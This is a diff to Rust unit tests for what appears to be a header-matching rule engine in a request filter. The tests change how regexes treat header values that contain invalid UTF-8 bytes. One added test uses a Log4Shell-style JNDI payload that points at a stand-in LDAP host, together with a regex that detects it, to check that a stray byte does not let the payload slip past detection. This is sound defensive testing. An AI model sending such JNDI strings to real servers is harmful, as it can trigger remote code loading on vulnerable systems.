@@ -745,9 +745,10 @@ fn header_byte_matching_folds_ascii_case_only() {
     assert!(r.eval(&c, &d));
     let rx = compile(r#"header = { name = "X-A", regex = "^ABC" }"#, &d).unwrap();
     assert!(r.eval(&rx, &d));
-    // In Unicode mode `.` is one UTF-8 character, never a lone invalid byte.
+    // A value that is not UTF-8 is also tested with each invalid byte as U+FFFD, so
+    // `.` covers it even though Unicode-mode `.` never matches a lone invalid byte.
     let dot = compile(r#"header = { name = "X-A", regex = "^ABC.$" }"#, &d).unwrap();
-    assert!(!r.eval(&dot, &d));
+    assert!(r.eval(&dot, &d));
     let any_byte = compile(r#"header = { name = "X-A", regex = "^ABC(?-u:.)$" }"#, &d).unwrap();
     assert!(r.eval(&any_byte, &d));
     r.headers
@@ -796,4 +797,41 @@ fn header_empty_needle_matches_any_value() {
     assert!(r.eval(&c, &d));
     let e = compile(r#"header = { name = "X-A", exact = "" }"#, &d).unwrap();
     assert!(r.eval(&e, &d));
+}
+
+/// Log4Shell-style probe with one invalid byte inside the part `.*` must cover.
+#[test]
+fn header_regex_dot_spans_an_invalid_byte() {
+    let d = Data::default();
+    let mut r = Req::new("GET", "/");
+    r.headers.insert(
+        "x-api-version",
+        HeaderValue::from_bytes(b"${jndi:ldap://evil.example/a\xff}").unwrap(),
+    );
+    let jndi = compile(
+        r#"header = { name = "X-Api-Version", regex = '\$\{jndi:.*\}' }"#,
+        &d,
+    )
+    .unwrap();
+    assert!(r.eval(&jndi, &d));
+    for rx in [r#"[^}]+\}$"#, r#"jndi:\S+$"#, r#"/a\D\}$"#] {
+        let m = compile(
+            &format!(r#"header = {{ name = "X-Api-Version", regex = '{rx}' }}"#),
+            &d,
+        )
+        .unwrap();
+        assert!(r.eval(&m, &d), "{rx}");
+    }
+    let not = compile(
+        r#"not = { header = { name = "X-Api-Version", regex = '\$\{jndi:.*\}' } }"#,
+        &d,
+    )
+    .unwrap();
+    assert!(!r.eval(&not, &d));
+    // A UTF-8 value is tested once, as before.
+    r.headers.insert(
+        "x-api-version",
+        HeaderValue::from_static("${jndi:ldap://evil.example/a}"),
+    );
+    assert!(r.eval(&jndi, &d));
 }
